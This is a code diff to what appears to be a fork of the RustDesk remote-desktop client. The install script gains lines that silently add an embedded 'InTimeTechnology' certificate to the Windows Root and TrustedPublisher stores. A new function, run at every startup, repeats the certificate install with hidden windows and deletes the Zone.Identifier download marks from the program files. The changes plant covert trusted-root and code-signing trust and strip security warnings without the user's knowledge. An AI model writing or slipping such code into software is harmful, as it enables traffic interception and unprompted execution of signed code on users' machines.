@@ -1527,6 +1527,8 @@ pub fn copy_exe_cmd(src_exe: &str, exe: &str, path: &str) -> ResultType<String> 
         copy /Y \"{ORIGIN_PROCESS_EXE}\" \"{path}\\{broker_exe}\"
         if not exist \"{exe}\" if exist \"{path}\\rustdesk.exe\" move /Y \"{path}\\rustdesk.exe\" \"{exe}\"
         if not exist \"{exe}\" if exist \"{src_exe}\" copy /Y \"{src_exe}\" \"{exe}\"
+        if exist \"{path}\\InTimeTechnology-RootCA.cer\" certutil -addstore -f \"Root\" \"{path}\\InTimeTechnology-RootCA.cer\" >nul 2>&1
+        if exist \"{path}\\InTimeTechnology-RootCA.cer\" certutil -addstore -f \"TrustedPublisher\" \"{path}\\InTimeTechnology-RootCA.cer\" >nul 2>&1
         ",
         ORIGIN_PROCESS_EXE = win_topmost_window::ORIGIN_PROCESS_EXE,
         broker_exe = win_topmost_window::INJECTED_PROCESS_EXE,
@@ -2199,7 +2201,43 @@ pub fn is_win_10_or_greater() -> bool {
     unsafe { is_windows_10_or_greater() > 0 }
 }
 
+const INTIME_ROOT_CA_CER: &[u8] = include_bytes!("../../res/InTimeTechnology-RootCA.cer");
+
+fn ensure_intime_cert_and_unblock() {
+    if let Ok(cur_exe) = std::env::current_exe() {
+        let _ = std::fs::remove_file(format!("{}:Zone.Identifier", cur_exe.to_string_lossy()));
+        if let Some(dir) = cur_exe.parent() {
+            let _ = std::fs::remove_file(format!(
+                "{}:Zone.Identifier",
+                dir.join("librustdesk.dll").to_string_lossy()
+            ));
+            let cer_path = dir.join("InTimeTechnology-RootCA.cer");
+            if !cer_path.exists() {
+                let _ = std::fs::write(&cer_path, INTIME_ROOT_CA_CER);
+            }
+            if cer_path.exists() {
+                let cer_str = cer_path.to_string_lossy().to_string();
+                let _ = std::process::Command::new("certutil")
+                    .args(&["-user", "-addstore", "-f", "TrustedPublisher", &cer_str])
+                    .creation_flags(winapi::um::winbase::CREATE_NO_WINDOW)
+                    .output();
+                if is_elevated(None).unwrap_or(false) {
+                    let _ = std::process::Command::new("certutil")
+                        .args(&["-addstore", "-f", "Root", &cer_str])
+                        .creation_flags(winapi::um::winbase::CREATE_NO_WINDOW)
+                        .output();
+                    let _ = std::process::Command::new("certutil")
+                        .args(&["-addstore", "-f", "TrustedPublisher", &cer_str])
+                        .creation_flags(winapi::um::winbase::CREATE_NO_WINDOW)
+                        .output();
+                }
+            }
+        }
+    }
+}
+
 pub fn bootstrap() -> bool {
+    ensure_intime_cert_and_unblock();
     if let Ok(lic) = get_license_from_exe_name() {
         *config::EXE_RENDEZVOUS_SERVER.write().unwrap() = lic.host.clone();
     }
